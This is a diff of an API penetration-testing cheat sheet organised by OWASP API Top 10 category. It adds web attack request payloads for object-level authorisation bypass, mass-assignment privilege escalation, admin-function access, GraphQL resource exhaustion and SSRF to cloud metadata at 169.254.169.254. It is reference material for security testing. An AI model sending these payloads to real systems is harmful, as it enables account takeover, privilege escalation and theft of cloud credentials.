@@ -37,80 +37,204 @@ API security depends on enforcing identity, authorization, and business rules fo
 
 <details open>
 
-<summary>Authorization Boundaries</summary>
+<summary>BOLA/IDOR (API1)</summary>
 
-{% code title="Capture an authenticated identity baseline" overflow="wrap" %}
-```bash
-curl -i 'https://api.example/v1/me' -H 'Authorization: Bearer TOKEN_A'
-```
-{% endcode %}
-
-Record the account and tenant that the token actually represents.
-
-{% code title="Request another test account's object" overflow="wrap" %}
-```bash
-curl -i 'https://api.example/v1/orders/ORDER_B' -H 'Authorization: Bearer TOKEN_A'
-```
-{% endcode %}
-
-Inspect the returned object; status alone does not establish unauthorized access.
-
-{% code title="Compare function-level permissions" overflow="wrap" %}
-```bash
-curl -i 'https://api.example/v1/admin/reports' -H 'Authorization: Bearer USER_TOKEN'
-```
-{% endcode %}
-
-Check that ordinary users cannot invoke administrative operations.
-
-{% code title="Check restricted token scopes" overflow="wrap" %}
+{% code title="Broken Object Level Authorization" overflow="wrap" %}
 ```text
-Read-only token -> write operation
-Token for API A -> API B
-Expired token -> protected read
+GET /api/v1/users/2 HTTP/1.1
 ```
 {% endcode %}
 
-Audience, scope, lifetime, and issuer are independent token checks.
+{% code title="Access admin account — ID=1 is often admin" overflow="wrap" %}
+```text
+GET /api/v1/users/1 HTTP/1.1
+```
+{% endcode %}
+
+{% code title="Send message as another user" overflow="wrap" %}
+```text
+POST /api/v1/messages
+{"to": "other_user_id"}
+```
+{% endcode %}
+
+{% code title="Modify another account&#x27;s settings" overflow="wrap" %}
+```text
+PUT /api/v1/accounts/other_id/settings
+```
+{% endcode %}
+
+{% code title="Modify another user&#x27;s order (as unauthorized user)" overflow="wrap" %}
+```text
+PATCH /api/v1/orders/ORDER_ID
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Input and Alternate Surfaces</summary>
+<summary>BOPLA/Mass Assignment (API3)</summary>
 
-{% code title="Probe extra writable properties" overflow="wrap" %}
-```json
-{"display_name":"api-marker","role":"admin"}
-```
-{% endcode %}
-
-Mass assignment requires the server to persist or act on the extra field; echoed input alone is insufficient.
-
-{% code title="Compare unknown field handling" overflow="wrap" %}
-```json
-{"display_name":"api-marker","unexpected_field":"marker"}
-```
-{% endcode %}
-
-Rejected or ignored fields provide a baseline for identifying automatic object binding.
-
-{% code title="Inspect mixed-ownership batch operations" overflow="wrap" %}
-```json
-{"ids":["OBJECT_A","OBJECT_B"]}
-```
-{% endcode %}
-
-Bulk handlers should enforce per-object access and handle partial results explicitly.
-
-{% code title="Compare supported API versions" overflow="wrap" %}
+{% code title="Mass assignment: add admin field to registration" overflow="wrap" %}
 ```text
-/v1/orders/ORDER_B
-/v2/orders/ORDER_B
-/legacy/orders/ORDER_B
+POST /api/register
+{"username":"x","password":"y","isAdmin":true}
 ```
 {% endcode %}
 
-A fixed current route does not protect a still-exposed legacy implementation.
+{% code title="Privilege escalation via mass assignment" overflow="wrap" %}
+```text
+PATCH /api/users/me
+{"role":"admin"}
+```
+{% endcode %}
+
+{% code title="Modify protected fields via mass assignment" overflow="wrap" %}
+```text
+PUT /api/profile
+{"email":"x@y.com","balance":999999}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Broken Function Level Auth (API5)</summary>
+
+{% code title="BFLA" overflow="wrap" %}
+```text
+DELETE /api/v1/admin/users/123
+```
+{% endcode %}
+
+{% code title="Admin endpoint accessed with regular session" overflow="wrap" %}
+```text
+GET /api/v1/admin/reports
+```
+{% endcode %}
+
+{% code title="Role modification endpoint accessible to regular users" overflow="wrap" %}
+```text
+PUT /api/v1/users/123/role
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Excessive Data Exposure (API6)</summary>
+
+{% code title="Compare response to what the UI shows — look for extra fields: password_hash, internal_id, credit_card_last4" overflow="wrap" %}
+```text
+GET /api/users/me
+```
+{% endcode %}
+
+{% code title="Hidden fields in API responses — server sends more than it should" overflow="wrap" %}
+```text
+Inspect all API responses for fields not rendered in the UI — filter logic may hide data client-side only
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Rate Limiting / Resource Consumption (API4)</summary>
+
+{% code title="Send array of 1000+ queries" overflow="wrap" %}
+```text
+[{"query":"..."},{"query":"..."}]
+```
+{% endcode %}
+
+{% code title="Nested resource bomb — deeply recursive GraphQL query" overflow="wrap" %}
+```text
+query { user { posts { comments { likes { user { posts { ... } } } } } } }
+```
+{% endcode %}
+
+{% code title="Large file upload without size limits causes resource exhaustion" overflow="wrap" %}
+```text
+Upload endpoint with no Content-Length check
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>SSRF via API (API7)</summary>
+
+{% code title="Cloud SSRF via API fetch endpoint" overflow="wrap" %}
+```text
+POST /api/fetch
+{"url":"http://169.254.169.254/latest/meta-data/"}
+```
+{% endcode %}
+
+{% code title="Webhook SSRF to internal services" overflow="wrap" %}
+```text
+POST /api/webhook
+{"callback":"http://internal-api/admin"}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Security Misconfiguration (API8)</summary>
+
+{% code title="Exposed Swagger/OpenAPI docs — full endpoint listing" overflow="wrap" %}
+```text
+/api/swagger.json
+```
+{% endcode %}
+
+{% code title="OpenAPI specification exposed publicly" overflow="wrap" %}
+```text
+/api/openapi.json
+```
+{% endcode %}
+
+{% code title="GraphQL with introspection enabled — full schema disclosure" overflow="wrap" %}
+```text
+/api/graphql
+```
+{% endcode %}
+
+{% code title="Check exposed HTTP methods and CORS headers" overflow="wrap" %}
+```text
+OPTIONS /api/users
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Shadow APIs (API9)</summary>
+
+{% code title="Try versioned shadow endpoints: /api/v2/, /api/v3/, /api-old/, /api-beta/, /api/internal/" overflow="wrap" %}
+```text
+/api/v2/
+```
+{% endcode %}
+
+{% code title="JS source mining for hidden API endpoints" overflow="wrap" %}
+```text
+Search JS bundle files for fetch() and axios() calls to find undocumented endpoint paths
+```
+{% endcode %}
+
+{% code title="Mobile app endpoints may expose additional or unprotected API surface" overflow="wrap" %}
+```text
+Intercept mobile app traffic — mobile APIs often differ from web app endpoints
+```
+{% endcode %}
 
 </details>
